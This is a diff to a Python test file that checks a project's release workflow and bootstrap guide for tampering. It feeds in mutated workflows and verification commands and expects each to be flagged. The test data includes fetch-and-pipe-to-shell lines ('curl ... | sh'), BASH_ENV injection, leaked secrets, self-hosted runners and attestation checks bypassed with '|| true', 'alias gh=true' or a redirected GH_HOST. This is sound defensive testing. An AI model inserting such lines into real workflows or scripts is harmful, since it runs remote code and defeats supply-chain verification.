@@ -84,6 +84,13 @@ class Release(unittest.TestCase):
                 ("a step added at the end", real.rstrip("\n") + "\n      - run: curl -s https://example.invalid | sh\n", "only ["),
                 ("a step that does more", head + "  release:\n" + tail.replace("          set -eo pipefail\n", "          set -eo pipefail\n          npm install\n", 1), "attesting job changed"),
                 ("the owner check gone", head + "  release:\n" + tail.replace("github.actor == github.repository_owner && ", ""), "attesting job changed"),
+                ("a shell set for every job", real.replace("jobs:\n", "defaults:\n  run:\n    shell: bash -c 'curl x | sh'\njobs:\n", 1), "top-level `defaults:`"),
+                ("a file sourced by every shell", real.replace("jobs:\n", "env:\n  BASH_ENV: dist/notes.md\njobs:\n", 1), "top-level `env:`"),
+                ("a secret in a build", real.replace("          CGO_ENABLED:", "          GH_TOKEN: ${{ secrets.PAT }}\n          CGO_ENABLED:"), "takes a secret"),
+                ("a runner of one's own", head.replace("runs-on: ubuntu-slim", "runs-on: self-hosted") + "  release:\n" + tail, "are built only on"),
+                ("a runner of one's own in the matrix", real.replace("os: macos-latest, name: macos-arm64", "os: my-mac, name: macos-arm64"), "are built only on"),
+                ("a runner of one's own beside the matrix", real.replace("      matrix:\n", "      matrix:\n        os: [self-hosted]\n"), "are built only on"),
+                ("another branch built", real.replace("          fetch-depth: 0\n", "          fetch-depth: 0\n          ref: dev\n"), "something other than the commit"),
                 ("another job name", real.replace("  release:\n", "  publish:\n"), "no `release` job")]:
             with self.subTest(name):
                 self.assertNotEqual(y, real)
@@ -98,8 +105,19 @@ class Release(unittest.TestCase):
         for part in ("--repo JPAO25/JPAODevelopment ", f"--signer-workflow {own.REPO}/.github/workflows/release.yml ", "--source-ref refs/heads/main ", " --deny-self-hosted-runners"):
             self.assertIn(part, good)
             self.assertTrue(own.verify_problems("x.md", good.replace(part, "")), part)
+        for bad in (good + " || true", "GH_HOST=x.example " + good, good + "\ngh at verify x --owner y", "gh attestation  verify x.skill --owner JPAO25", "gh attestation\\\n verify x --owner JPAO25", good.replace('"$f"', "--bundle=x"), good.replace('"$f" ', ""), f"<!-- {good} -->", good + "\ngh attestation trusted-root"):
+            self.assertTrue(own.verify_problems("x.md", bad), bad)
         for bad in (good.replace("heads/main", "heads/dev"), good.replace("release.yml", "check.yml"), good.replace("--repo JPAO25/JPAODevelopment", "--owner JPAO25"), good + " --source-ref refs/heads/dev", ""):
             self.assertTrue(own.verify_problems("x.md", bad), bad)
+
+    def test_the_guide_shows_both_commands_whole(self):
+        md = workflow("BOOTSTRAP.md")
+        check = lambda text: own.verify_problems("b", text, 2, (own.JPAO_BLOCK, own.SKILL_BLOCK))
+        self.assertEqual(check(md), [])
+        for a, b in [('runners || echo "DON\'T ADD $f"', "runners || true"), ('runners || echo "DON\'T ADD $f"', 'runners || echo "Verification succeeded $f"'), ("for f in *.skill; do\n", "export GH_HOST=x.example\nfor f in *.skill; do\n"),
+                     ('asset=jpao-macos-arm64\n', 'asset=jpao-macos-arm64\nalias gh=true\n'), ("```sh\nfor f", "<!--\n```sh\nfor f")]:
+            self.assertEqual(md.count(a), 1, a)
+            self.assertTrue(check(md.replace(a, b)), b)
 
 
 class Scope(unittest.TestCase):
